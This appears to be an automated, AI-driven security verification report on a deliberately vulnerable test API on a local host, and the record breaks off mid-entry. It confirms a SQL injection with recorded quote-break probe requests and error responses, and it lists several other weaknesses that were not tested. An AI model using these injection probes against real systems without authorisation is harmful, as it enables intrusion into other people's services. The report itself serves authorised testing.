@@ -1,0 +1,2915 @@
+meta:
+  schema_version: 1
+  generated: '2026-12-24T09:04:21.266096Z'
+  verifier_version: 0.1.0a1 (d8af09e3, 2026-12-24)
+  model: claude-sonnet-5
+  profile: claude
+  model_effort: low
+  model_calls: 66
+  source_assessment: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/.work/runs/vampi/standard/20261224-085251/assessment/appsec-assessment-vampi-standard.yaml
+  source_assessment_sha256: 54b0d598535fe1f92b770ce7f421f54b339b41b3aee749fe6d1936f48443f68d
+  target:
+    base_url: http://127.0.0.1:32768
+    environment: local
+    reachable: null
+    detected_build: null
+    build_match: unknown
+  scope:
+    file: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/.work/runs/vampi/standard/20261224-085251/verification/scope.yaml
+    sha256: 2213872cec1698c826dc477f4cac192911af14b79be001061b4296f3827078a4
+    owner: appsec-analyzer-test suite
+    window_from: '2026-12-24T08:59:14Z'
+    window_until: '2026-12-24T21:04:14Z'
+  authorization:
+    confirmed: true
+    mode: ci-flag
+    at: '2026-12-24T09:04:15.073629Z'
+  limits:
+    max_requests: 2000
+    max_attempts: 12
+    max_calls: 2667
+    max_duration_s: 9600.0
+    rate_rps: 5
+    cost_limit_usd: 30.0
+  identities:
+  - role: account-1
+    authenticated: true
+  - role: account-2
+    authenticated: true
+  - role: admin-1
+    authenticated: true
+  summary:
+    confirmed: 3
+    shown_without_exploit: 0
+    not_reproducible: 0
+    blocked: 0
+    inconclusive: 4
+    not_attempted: 14
+    total: 21
+    confirmed_in_code: 2
+  safety:
+    mode: intrusive
+    read_only: false
+    access_restrictions_assumed: true
+    destructive_actions: forbidden
+    state_changes_cleaned: false
+  contacted_target: true
+  interrupted: false
+  earlier_hints: true
+  model_phases:
+    Test agent:
+      calls: 47
+      seconds: 498.98
+      usd: 0.8264748000000003
+    Technical QA:
+      calls: 6
+      seconds: 76.154
+      usd: 0.18756219999999996
+    Presentation:
+      calls: 8
+      seconds: 87.294
+      usd: 0.11464219999999999
+    Evidence QA:
+      calls: 3
+      seconds: 14.416
+      usd: 0.06275499999999999
+  api_prices: true
+  show_costs: true
+results:
+- result_id: VF-001
+  finding_ref:
+    id: T-003
+    match_key: models/user_model.py|CWE-89
+    instance: models/user_model.py:73
+    title: SQL injection in username lookup — models/user_model.py:73
+    cwe: CWE-89
+    variant: variant-001
+    variant_digest: 118b3270fea7154f413f4a9a9ee497048efb469ecc475ad966fae23e1175b6a1
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: behavioural-difference'
+  verdict: confirmed
+  confidence: medium
+  rationale: 'The Verifier''s control-character probe on the username path parameter
+    (GET /users/v1/{username}) showed a stable behavioural split: unbalanced quote
+    ('') consistently caused a 500 engine error, while its balanced counterpart ('''')
+    and the double-quote/backtick breaks/balances all returned 404. This matches the
+    finding''s hypothesis that the username is interpolated unsanitized into a raw
+    SQL SELECT via f-string (models/user_model.py:73), since an unescaped single quote
+    breaks the SQL string literal and causes a backend SQL error, while the escaped/balanced
+    version parses without error. The split was reproduced twice (steps 2-13), confirming
+    it is not noise.'
+  proof:
+    checked: true
+    contract: 3
+    steps:
+    - 2
+    - 3
+    - 4
+    - 5
+    - 6
+    - 7
+    - 8
+    - 9
+    - 10
+    - 11
+    - 12
+    - 13
+    kind: boolean
+    form: engine-error
+    tested_path: /users/v1/{username}
+    variant: variant-001
+    hypothesis: The Verifier's control-character probe on this input, run before the
+      declared experiment (VER-054)
+    observation_pointer: null
+    scope: cited requests only
+  identities_used:
+  - anonymous
+  state_changes: []
+  deviation: null
+  observations:
+  - Only the single-quote metacharacter triggered engine errors; double-quote and
+    backtick did not, consistent with a single-quoted SQL string literal context.
+  - 'Application screenshot unavailable: no application page showing the confirmed
+    effect was captured; for API-only findings the recorded HTTP exchanges are the
+    primary evidence.'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-003-118b3270fea7154f-exchanges.json
+    redacted: true
+    sha256: 8914ca38387a4bd63fb02ab5d4c006073154cffc7cca80dc00e0fcfefde9dddd
+  - kind: har
+    path: evidence/T-003-118b3270fea7154f-poc.har
+    redacted: true
+    sha256: 43b9d0d89cd37efdec618431e941101254fe7c7a87beb604155d3a437e184c67
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-003-118b3270fea7154f-sql-injection-in-username-lookup-http-1.png
+    sha256: ddfd444ed1e6d46e20276855d98a5a14a36aa97c49d9b70ca1f3c3cb2665cde5
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 1
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-003-118b3270fea7154f-sql-injection-in-username-lookup-http-2.png
+    sha256: d3f67285f7ef38ca2aa81e398383598fc059b7eca801b35efe73155e61eebb10
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: test-agent
+    reviewable: true
+  poc:
+    file: evidence/T-003-118b3270fea7154f-poc.har
+    steps:
+    - step: 2
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin%27 as anonymous
+        → 500, 44702 bytes
+      decisive: true
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin%27%27 as anonymous
+        → 404, 48 bytes
+      decisive: true
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin%22 as anonymous
+        → 404, 48 bytes
+      decisive: true
+    - step: 5
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin%22%22 as anonymous
+        → 404, 48 bytes
+      decisive: true
+    - step: 6
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin%60 as anonymous
+        → 404, 48 bytes
+      decisive: true
+    - step: 7
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin%60%60 as anonymous
+        → 404, 48 bytes
+      decisive: true
+    - step: 8
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin%27 as anonymous
+        → 500, 44702 bytes
+      decisive: true
+    - step: 9
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin%27%27 as anonymous
+        → 404, 48 bytes
+      decisive: true
+    - step: 10
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin%22 as anonymous
+        → 404, 48 bytes
+      decisive: true
+    - step: 11
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin%22%22 as anonymous
+        → 404, 48 bytes
+      decisive: true
+    - step: 12
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin%60 as anonymous
+        → 404, 48 bytes
+      decisive: true
+    - step: 13
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin%60%60 as anonymous
+        → 404, 48 bytes
+      decisive: true
+    shown:
+    - step: 2
+      request: 'GET /users/v1/admin%27 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 15
+      response: "HTTP/1.1 500 Internal Server Error\nserver: Werkzeug/2.2.3 Python/3.11.15\n\
+        date: Thu, 24 Dec 2026 09:04:26 GMT\ncontent-type: text/html; charset=utf-8\n\
+        content-length: 44702\nconnection: close\n\n<!doctype html>\n<html lang=en>\n\
+        \  <head>\n    <title>sqlalchemy.exc.OperationalError: (sqlite3.OperationalError)\
+        \ unrecognized token: \"[credential withheld]\"\n[SQL: SELECT * FROM users\
+        \ WHERE username = [credential withheld]]\n(Background on this error at: https://sqlalche.me/e/20/e3q8)\n\
+        \ // Werkzeug Debugger</title>\n    <link rel=\"stylesheet\" href=\"?__debugger__=yes&amp;cmd=resource&amp;f=style.css\"\
+        >\n    <link rel=\"shortcut icon\"\n        href=\"?__debugger__=yes&amp;cmd=resource&amp;f=console.png\"\
+        >\n    <script src=\"?__debugger__=yes&amp;cmd=resource&amp;f=debugger.js\"\
+        ></script>\n    <script>\n      var CONSOLE_MODE = false,\n          EVALEX\
+        \ = true,\n          EVALEX_TRUSTED = false,\n          SECRET = \"[credential\
+        \ withheld]\";\n    </script>\n  </head>\n  <body style=\"background-color:\
+        \ #fff\">\n    <div class=\"debugger\">\n<h1>OperationalError</h1>\n<div class=\"\
+        detail\">\n  <p class=\"errormsg\">sqlalchemy.exc.OperationalError: (sqlite3.OperationalError)\
+        \ unrecognized token: &#34;&#39;admin&#39;&#39;&#34;\n[SQL: SELECT * FROM\
+        \ users WHERE username = &#39;admin&#39;&#39;]\n(Background on this error\
+        \ at: https://sqlalche.me/e/20/e3q8)\n</p>\n</div>\n<h2 class=\"traceback\"\
+        >Traceback <em>(most recent call last)</em></h2>\n<div class=\"traceback\"\
+        >\n  <h3></h3>\n  <ul><li><div class=\"frame\" id=\"frame-139909412165888\"\
+        >\n  <h4>File <cite class=\"filename\">\"/usr/local/lib/python3.11/site-packages/sqlalchemy/engine/base.py\"\
+        </cite>,\n      line <em class=\"line\">1964</em>,\n      in <code class=\"\
+        function\">_exec_single_context<\n[… characters 1 to 1500 shown of a 44702-byte\
+        \ answer; full response in evidence/T-003-118b3270fea7154f-poc.har]"
+      role: attack
+      role_label: Unbalanced single quote in username triggers backend SQL error
+      request_excerpt: GET /users/v1/admin' HTTP/1.1
+      response_excerpt: 'HTTP/1.1 500 Internal Server Error
+
+
+        [answer withheld from models; kept for the operator in the HAR file]'
+      facts:
+      - 'Verifier''s observation: engine error'
+      withheld: true
+    - step: 3
+      request: 'GET /users/v1/admin%27%27 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:04:26 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        { "status": "fail", "message": "User not found"}'
+      role: control
+      role_label: Balanced single quotes (escaped) return normal not-found response
+      request_excerpt: GET /users/v1/admin'' HTTP/1.1
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+
+        [answer withheld from models; kept for the operator in the HAR file]'
+      facts:
+      - 'Verifier''s observation: no engine error'
+      withheld: true
+    - step: 4
+      request: 'GET /users/v1/admin%22 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:04:26 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        { "status": "fail", "message": "User not found"}'
+      role: control
+      role_label: Non-SQL metacharacter (double quote) returns normal not-found response
+      request_excerpt: GET /users/v1/admin" HTTP/1.1
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+
+        [answer withheld from models; kept for the operator in the HAR file]'
+      facts:
+      - 'Verifier''s observation: no engine error'
+      withheld: true
+    - step: 8
+      request: 'GET /users/v1/admin%27 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 9
+      response: "HTTP/1.1 500 Internal Server Error\nserver: Werkzeug/2.2.3 Python/3.11.15\n\
+        date: Thu, 24 Dec 2026 09:04:27 GMT\ncontent-type: text/html; charset=utf-8\n\
+        content-length: 44702\nconnection: close\n\n<!doctype html>\n<html lang=en>\n\
+        \  <head>\n    <title>sqlalchemy.exc.OperationalError: (sqlite3.OperationalError)\
+        \ unrecognized token: \"[credential withheld]\"\n[SQL: SELECT * FROM users\
+        \ WHERE username = [credential withheld]]\n(Background on this error at: https://sqlalche.me/e/20/e3q8)\n\
+        \ // Werkzeug Debugger</title>\n    <link rel=\"stylesheet\" href=\"?__debugger__=yes&amp;cmd=resource&amp;f=style.css\"\
+        >\n    <link rel=\"shortcut icon\"\n        href=\"?__debugger__=yes&amp;cmd=resource&amp;f=console.png\"\
+        >\n    <script src=\"?__debugger__=yes&amp;cmd=resource&amp;f=debugger.js\"\
+        ></script>\n    <script>\n      var CONSOLE_MODE = false,\n          EVALEX\
+        \ = true,\n          EVALEX_TRUSTED = false,\n          SECRET = \"[credential\
+        \ withheld]\";\n    </script>\n  </head>\n  <body style=\"background-color:\
+        \ #fff\">\n    <div class=\"debugger\">\n<h1>OperationalError</h1>\n<div class=\"\
+        detail\">\n  <p class=\"errormsg\">sqlalchemy.exc.OperationalError: (sqlite3.OperationalError)\
+        \ unrecognized token: &#34;&#39;admin&#39;&#39;&#34;\n[SQL: SELECT * FROM\
+        \ users WHERE username = &#39;admin&#39;&#39;]\n(Background on this error\
+        \ at: https://sqlalche.me/e/20/e3q8)\n</p>\n</div>\n<h2 class=\"traceback\"\
+        >Traceback <em>(most recent call last)</em></h2>\n<div class=\"traceback\"\
+        >\n  <h3></h3>\n  <ul><li><div class=\"frame\" id=\"frame-139909412170496\"\
+        >\n  <h4>File <cite class=\"filename\">\"/usr/local/lib/python3.11/site-packages/sqlalchemy/engine/base.py\"\
+        </cite>,\n      line <em class=\"line\">1964</em>,\n      in <code class=\"\
+        function\">_exec_single_context<\n[… characters 1 to 1500 shown of a 44702-byte\
+        \ answer; full response in evidence/T-003-118b3270fea7154f-poc.har]"
+      role: attack
+      role_label: Repeat of the single-quote break, same SQL engine error
+      request_excerpt: GET /users/v1/admin' HTTP/1.1
+      response_excerpt: 'HTTP/1.1 500 Internal Server Error
+
+
+        [answer withheld from models; kept for the operator in the HAR file]'
+      facts:
+      - 'Verifier''s observation: engine error'
+      withheld: true
+    - step: 9
+      request: 'GET /users/v1/admin%27%27 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 3
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:04:27 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        { "status": "fail", "message": "User not found"}'
+      role: control
+      role_label: Repeat of the balanced single-quote control, normal response
+      request_excerpt: GET /users/v1/admin'' HTTP/1.1
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+
+        [answer withheld from models; kept for the operator in the HAR file]'
+      facts:
+      - 'Verifier''s observation: no engine error'
+      withheld: true
+    - step: 5
+      request: 'GET /users/v1/admin%22%22 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:04:26 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        { "status": "fail", "message": "User not found"}'
+      role: control
+      role_label: balanced '"'
+      request_excerpt: 'GET /users/v1/admin%22%22 HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+        content-type: application/json
+
+
+        { "status": "fail", "message": "User not found"}'
+      facts:
+      - 'engine error: no'
+      withheld: true
+      composed_by: verifier
+    - step: 7
+      request: 'GET /users/v1/admin%60%60 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:04:27 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        { "status": "fail", "message": "User not found"}'
+      role: control
+      role_label: balanced '`'
+      request_excerpt: 'GET /users/v1/admin%60%60 HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+        content-type: application/json
+
+
+        { "status": "fail", "message": "User not found"}'
+      facts:
+      - 'engine error: no'
+      withheld: true
+      composed_by: verifier
+    - step: 11
+      request: 'GET /users/v1/admin%22%22 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:04:27 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        { "status": "fail", "message": "User not found"}'
+      role: control
+      role_label: balanced '"'
+      request_excerpt: 'GET /users/v1/admin%22%22 HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+        content-type: application/json
+
+
+        { "status": "fail", "message": "User not found"}'
+      facts:
+      - 'engine error: no'
+      withheld: true
+      composed_by: verifier
+    - step: 13
+      request: 'GET /users/v1/admin%60%60 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:04:28 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        { "status": "fail", "message": "User not found"}'
+      role: control
+      role_label: balanced '`'
+      request_excerpt: 'GET /users/v1/admin%60%60 HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+        content-type: application/json
+
+
+        { "status": "fail", "message": "User not found"}'
+      facts:
+      - 'engine error: no'
+      withheld: true
+      composed_by: verifier
+    - step: 6
+      request: 'GET /users/v1/admin%60 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:04:26 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        { "status": "fail", "message": "User not found"}'
+      role: attack
+      role_label: syntax break '`'
+      request_excerpt: 'GET /users/v1/admin%60 HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+        content-type: application/json
+
+
+        { "status": "fail", "message": "User not found"}'
+      facts:
+      - 'engine error: no'
+      withheld: true
+      composed_by: verifier
+    - step: 10
+      request: 'GET /users/v1/admin%22 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 3
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:04:27 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        { "status": "fail", "message": "User not found"}'
+      role: attack
+      role_label: syntax break '"'
+      request_excerpt: 'GET /users/v1/admin%22 HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+        content-type: application/json
+
+
+        { "status": "fail", "message": "User not found"}'
+      facts:
+      - 'engine error: no'
+      withheld: true
+      composed_by: verifier
+    - step: 12
+      request: 'GET /users/v1/admin%60 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:04:28 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        { "status": "fail", "message": "User not found"}'
+      role: attack
+      role_label: syntax break '`'
+      request_excerpt: 'GET /users/v1/admin%60 HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+        content-type: application/json
+
+
+        { "status": "fail", "message": "User not found"}'
+      facts:
+      - 'engine error: no'
+      withheld: true
+      composed_by: verifier
+    presentation:
+      composed_by: test-agent
+      summary: An unauthenticated GET to /users/v1/{username} with a single quote
+        in the username (admin') causes a backend SQL engine error (HTTP 500), proving
+        the value reaches the SQL engine unsanitized. Escaping the quote (admin'')
+        or using non-SQL metacharacters (", `) returns the normal 404 'not found'
+        response instead, showing the break is specific to unbalanced SQL syntax and
+        not a generic parsing issue.
+      left_out:
+      - the excerpt of step 2, whose answer is withheld or not kept
+      - the excerpt of step 3, whose answer is withheld or not kept
+      - the excerpt of step 4, whose answer is withheld or not kept
+      - the excerpt of step 8, whose answer is withheld or not kept
+      - the excerpt of step 9, whose answer is withheld or not kept
+      not_shown:
+      - 5
+      - 6
+      - 7
+      - 10
+      - 11
+      - 12
+      - 13
+    why:
+      lead: SQL injection through username, because only a syntax break in username
+        makes the backend fail with an engine error.
+      checks:
+      - ok: true
+        name: Why this proves it
+        text: Only the syntax break raised a backend engine error, its balanced counterpart
+          did not, so the backend parses the input as code.
+      - ok: true
+        name: All steps
+        text: 'balanced "''", steps 3, 9: no engine error; balanced ''"'', steps 5,
+          11: no engine error; balanced ''`'', steps 7, 13: no engine error; syntax
+          break "''", steps 2, 8: engine error; syntax break ''"'', steps 4, 10: no
+          engine error; syntax break ''`'', steps 6, 12: no engine error.'
+      closing: The Verifier checked this in code against the recorded steps; a model's
+        verdict alone never confirms.
+  planning:
+  - step: 1
+    path: /users/v1/{username}
+    hypothesis: The Verifier's control-character probe on this input, run before the
+      declared experiment (VER-054)
+  evidence_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    visual_review: performed
+    images_reviewed:
+    - evidence/T-003-118b3270fea7154f-sql-injection-in-username-lookup-http-2.png
+    reason: Evidence text and layout checks passed; 1 screenshot reviewed.
+    issues: []
+    presentations: []
+    variants:
+    - T-003-118b3270fea7154f
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: A confirmed verdict whose proof check passed is not reviewed (VER-046).
+    issues: []
+  selection_reason: null
+  target_location:
+    source_file: models/user_model.py
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-24T09:04:21.267320Z'
+    finished: '2026-12-24T09:05:17.513796Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-002
+  finding_ref:
+    id: T-011
+    match_key: api_views/users.py|CWE-915
+    instance: api_views/users.py:60
+    title: Mass assignment of admin flag at registration — api_views/users.py:60
+    cwe: CWE-915
+    variant: v1
+    variant_digest: 0fd473b90ce4b4d0184ed18cf9125f01f2cd386eb0f29b11c76d2473545c01c8
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-915
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-915
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: api_views/users.py
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-003
+  finding_ref:
+    id: T-012
+    match_key: api_views/users.py|CWE-915
+    instance: api_views/users.py:66
+    title: Registration lets callers self-assign admin — api_views/users.py:66
+    cwe: CWE-915
+    variant: v1
+    variant_digest: b00d64e47e78f6c61e50e0119276841aa8e3903194b73f8a055d34532c726d66
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-915
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-915
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: api_views/users.py
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-004
+  finding_ref:
+    id: T-002
+    match_key: api_views/users.py|CWE-620
+    instance: api_views/users.py:189
+    title: Password change does not require the current password — api_views/users.py:189
+    cwe: CWE-620
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-620
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-620
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: api_views/users.py
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-005
+  finding_ref:
+    id: T-006
+    match_key: api_views/users.py|password-weak
+    instance: api_views/users.py:93
+    title: Plaintext password storage and comparison — api_views/users.py:93
+    cwe: CWE-256
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-256
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-256
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: api_views/users.py
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-006
+  finding_ref:
+    id: T-001
+    match_key: config.py|hardcoded-key
+    instance: config.py:13
+    title: Hardcoded Flask SECRET_KEY literal — config.py:13
+    cwe: CWE-798
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-798
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-798
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: config.py
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-007
+  finding_ref:
+    id: T-007
+    match_key: app.py|CWE-489
+    instance: app.py:19
+    title: Flask debug mode enabled on all interfaces — app.py:19
+    cwe: CWE-489
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-489
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-489
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: app.py
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-008
+  finding_ref:
+    id: T-016
+    match_key: api_views/users.py|CWE-204
+    instance: api_views/users.py:106
+    title: User enumeration and unthrottled login and registration — api_views/users.py:106
+    cwe: CWE-204
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-204
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-204
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: api_views/users.py
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-009
+  finding_ref:
+    id: T-013
+    match_key: .github/workflows/docker-image.yml|sig-verify
+    instance: .github/workflows/docker-image.yml:1
+    title: Missing Container Image Signing — docker-image.yml:1
+    cwe: CWE-347
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-347
+  verdict: not-attempted
+  confidence: null
+  rationale: no supported proof method for CWE-347
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations: []
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning: []
+  evidence_review: null
+  technical_review: null
+  selection_reason: null
+  target_location:
+    source_file: .github/workflows/docker-image.yml
+    source_line: null
+  readiness: unsupported
+  scheduled: false
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-010
+  finding_ref:
+    id: T-014
+    match_key: .github/workflows/docker-image.yml|CWE-829
+    instance: .github/workflows/docker-image.yml:22
+    title: CI actions pinned to mutable tags in GitHub workflow
+    cwe: CWE-829
+    variant: null
+    variant_digest: null
+  class: null
+  eligibility:
+    status: unsupported
+    reason: no supported proof method for CWE-829
+  verdict: not-attempted
+  confidence: null
